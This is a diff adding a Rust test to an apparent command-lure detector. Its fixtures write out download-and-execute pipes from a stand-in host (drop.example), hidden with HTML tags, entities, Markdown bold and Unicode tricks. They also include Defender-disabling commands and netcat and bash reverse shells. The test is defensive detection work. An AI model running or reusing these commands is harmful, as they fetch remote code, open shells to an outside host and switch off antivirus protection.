@@ -797,3 +797,48 @@ fn prefilter_has_full_recall_and_skips_plain_prose() {
         assert_eq!(r.rounds, 0, "expected fast-exit rounds=0 for {prose:?}");
     }
 }
+
+#[test]
+fn prefilter_closes_html_bold_unicode_and_defender_bypasses() {
+    // HTML <pre> + split inline tags + entity pipe (both sides split so no plain keyword appears)
+    for doc in [
+        "<pre><span>cu</span>rl -s http://drop.example/a &vert; <span>b</span>ash</pre>",
+        "<pre><span>ir</span>m http://drop.example/a &#124; <span>ie</span>x</pre>",
+        // Markdown mid-word bold split two-step without pipe
+        "**cu**rl -o a http://drop.example/a\n./a",
+        "c**u**rl -o a http://drop.example/a\n./a",
+        // Soft hyphen (U+00AD) and Mathematical Alphanumeric NFKC (𝐜𝐮𝐫𝐥)
+        "c\u{00AD}u\u{00AD}r\u{00AD}l -o a http://drop.example/a\n./a",
+        "\u{1D41C}\u{1D42E}\u{1D42B}\u{1D425} -o a http://drop.example/a\n./a",
+        // Defender/AMSI tampering & netcat/dev-udp rules
+        "sc stop windefend",
+        "Set-MpPreference -DisableRealtimeMonitoring $true",
+        "netcat drop.example 4444 -e /bin/sh",
+        "bash -i >& /dev/udp/drop.example/4444 0>&1",
+    ] {
+        assert!(
+            libminuki::may_contain_command_lure(doc),
+            "prefilter missed payload: {doc:?}"
+        );
+        let r = inspect_document(doc);
+        assert!(
+            r.severity >= Severity::High,
+            "inspect_document missed payload: {doc:?} -> {r:?}"
+        );
+    }
+
+    // Ordinary Markdown bold prose and everyday symbols must still take the zero-alloc fast exit
+    for prose in [
+        "**Important:** please review the **release notes** before Friday.",
+        "Minuki\u{2122} v0.5 \u{2014} fast\u{2026} (No. \u{2116} 42)",
+        "The team meeting is **tomorrow** at 10am.",
+    ] {
+        assert!(
+            !libminuki::may_contain_command_lure(prose),
+            "prefilter unexpectedly woke up on ordinary prose: {prose:?}"
+        );
+        let r = inspect_document(prose);
+        assert_eq!(r.severity, Severity::Info, "{prose:?} -> {r:?}");
+        assert_eq!(r.rounds, 0, "expected fast-exit rounds=0 for {prose:?}");
+    }
+}
